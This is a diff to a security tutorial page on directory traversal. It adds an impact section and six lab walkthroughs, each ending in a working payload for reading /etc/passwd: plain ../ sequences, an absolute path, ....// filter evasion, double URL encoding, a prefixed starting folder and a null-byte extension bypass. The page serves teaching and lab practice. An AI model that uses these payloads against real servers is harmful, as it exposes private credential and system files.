@@ -4,7 +4,21 @@
 
 > **In plain words:** A changed file path makes the server hand over files it should keep private.
 
-**On this page:** [What it is](#what-it-is) · [How it works](#how-it-works) · [Types](#types) · [Getting past common filters](#getting-past-common-filters) · [Mitigation](#mitigation)
+"Please bring me photo 218." No problem. "Please go up three floors, into the private office, and bring me the password list." If the server says "no problem" again, you've found directory traversal.
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [How it works](#how-it-works) · [Types](#types) · [Labs](#labs) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (6)</b></summary>
+
+1. [Simple case](#lab-simple-case)
+2. [Traversal blocked, absolute path accepted](#lab-traversal-blocked-absolute-path-accepted)
+3. [Traversal removed once](#lab-traversal-removed-once)
+4. [Traversal removed before a second decode](#lab-traversal-removed-before-a-second-decode)
+5. [Start of the path is checked](#lab-start-of-the-path-is-checked)
+6. [File ending is checked](#lab-file-ending-is-checked)
+
+</details>
 
 ## What it is
 
@@ -13,6 +27,12 @@ Directory traversal, also called path traversal, uses sequences such as `../` to
 - Application code and data
 - Passwords for back-end systems
 - Sensitive operating system files
+
+## Impact
+
+- Passwords, keys and source code are read.
+- The attacker learns enough to plan the next step.
+- If files can also be written, the attacker may take over the server.
 
 ## How it works
 
@@ -35,17 +55,96 @@ https://insecure-website.com/loadImage?filename=..\..\..\windows\win.ini
 | Absolute path | `GET /view?file=/etc/passwd` | `readfile($_GET['file']);` |
 | Full control of the file name | `POST /export` with `filename=../../config.php` | `new File(request.getParameter("filename"));` |
 
-## Getting past common filters
+## Labs
 
-| Filter | Bypass |
-|---|---|
-| Blocks `../` but accepts full paths | `/etc/passwd` |
-| Removes `../` once | `....//....//....//etc/passwd` |
-| Blocks plain `../` | URL-encode it: `%2e%2e%2f`, or twice: `%252e%252e%252f` |
-| Requires a starting folder | `/var/www/images/../../../etc/passwd` |
-| Requires a file ending | `../../../etc/passwd%00.png` |
+In all six labs, the goal is to read `/etc/passwd`. Start the same way: open a product, find the image request in Burp and send it to Repeater. Then change `filename`.
 
-`%00` is a null byte. In older software it ends the text early, so `.png` is ignored.
+### Lab: Simple case
+
+**Goal:** Read `/etc/passwd`.
+
+**Method:** Go up three folders, then down to the file.
+
+**Steps**
+
+1. Set the file name and send it:
+
+```text
+../../../etc/passwd
+```
+
+### Lab: Traversal blocked, absolute path accepted
+
+**Goal:** Read `/etc/passwd`.
+
+**Method:** `../` is blocked, so give the full address of the file.
+
+**Steps**
+
+1. Try `../../../etc/passwd`. It fails.
+2. Send:
+
+```text
+/etc/passwd
+```
+
+### Lab: Traversal removed once
+
+**Goal:** Read `/etc/passwd`.
+
+**Method:** The filter removes `../` one time. What remains of `....//` is `../`.
+
+**Steps**
+
+1. Send:
+
+```text
+....//....//....//etc/passwd
+```
+
+### Lab: Traversal removed before a second decode
+
+**Goal:** Read `/etc/passwd`.
+
+**Method:** The filter checks first and decodes afterwards. Encode twice, so it sees nothing suspicious.
+
+**Steps**
+
+1. Try `%2e%2e%2f`. It fails.
+2. Encode the percent sign too and send:
+
+```text
+..%252f..%252f..%252fetc/passwd
+```
+
+### Lab: Start of the path is checked
+
+**Goal:** Read `/etc/passwd`.
+
+**Method:** Begin with the folder the site expects, then walk out of it.
+
+**Steps**
+
+1. See that the normal value starts with `/var/www/images/`.
+2. Send:
+
+```text
+/var/www/images/../../../etc/passwd
+```
+
+### Lab: File ending is checked
+
+**Goal:** Read `/etc/passwd`.
+
+**Method:** `%00` is a null byte. In older software it ends the text early, so `.png` satisfies the check but is ignored.
+
+**Steps**
+
+1. Send:
+
+```text
+../../../etc/passwd%00.png
+```
 
 ## Mitigation
 
